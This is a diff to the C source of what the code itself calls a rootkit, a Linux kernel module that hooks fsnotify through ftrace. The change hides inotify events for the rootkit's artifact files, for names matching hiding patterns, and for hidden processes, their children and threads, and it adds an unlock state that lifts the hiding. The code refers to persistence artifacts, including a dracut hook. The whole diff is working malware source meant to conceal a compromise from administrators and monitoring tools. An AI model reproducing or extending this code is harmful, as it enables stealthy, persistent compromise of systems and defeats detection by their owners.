@@ -8,6 +8,8 @@
 #include "../include/core.h"
 #include "../ftrace/hook_helper.h"
 #include "../include/hiding_directory_def.h"
+#include "../include/nch_str.h"
+#include "../include/hidden_pids.h"
 #include "../include/hiding_stat.h"
 
 /*
@@ -42,31 +44,32 @@ static int (*orig_fsnotify)(__u32, const void *, int,
  */
 static notrace bool notify_name_hidden(const char *name)
 {
-    int i;
+    int i, pid;
+    bool unlocked;
 
     if (!name)
         return false;
 
-    /* Match the same nch_patterns used by directory/stat/TCP hiding. */
-    for (i = 0; nch_patterns[i]; i++) {
-        if (strstr(name, nch_patterns[i]))
-            return true;
+    /* fsnotify events can run while the caller holds filesystem locks, so
+     * only the CACHED unlock state is safe here — nch_should_hide_name()
+     * would call nch_unlock_probe() (filp_open/kernel_read) per event and
+     * deadlocked early boot (lvm2/tmpfiles waiting on inotify). */
+    unlocked = nch_unlock_cached_state();
+
+    if (nch_is_artifact_name(name))
+        return !unlocked;
+
+    if (!unlocked) {
+        for (i = 0; nch_patterns[i]; i++) {
+            if (ci_contains(name, nch_patterns[i]))
+                return true;
+        }
     }
 
-    /* Artifact files not covered by nch_patterns: trigger tmpfile
-     * (.cache_ld), persistence dir (.cache_sys), unlock (.cache_unlock).
-     * Prefix-match covers all .cache_* artifacts the rootkit creates. */
-    if (name[0] == '.' && strncmp(name + 1, "cache_", 6) == 0)
-        return true;
+    if (kstrtoint(name, 10, &pid) < 0)
+        return false;
 
-    /* Persistence hook/service names — hidden from directory scans. */
-    if (strcmp(name, nch_paf_5()) == 0 ||
-        strcmp(name, nch_paf_3()) == 0 ||
-        strcmp(name, nch_paf_4()) == 0 ||  /* dracut hook */
-        strncmp(name, nch_paf_6(), 12) == 0)
-        return true;
-
-    return false;
+    return is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid);
 }
 static notrace int hook_fsnotify(__u32 mask, const void *data, int data_type,
                                  struct inode *dir,
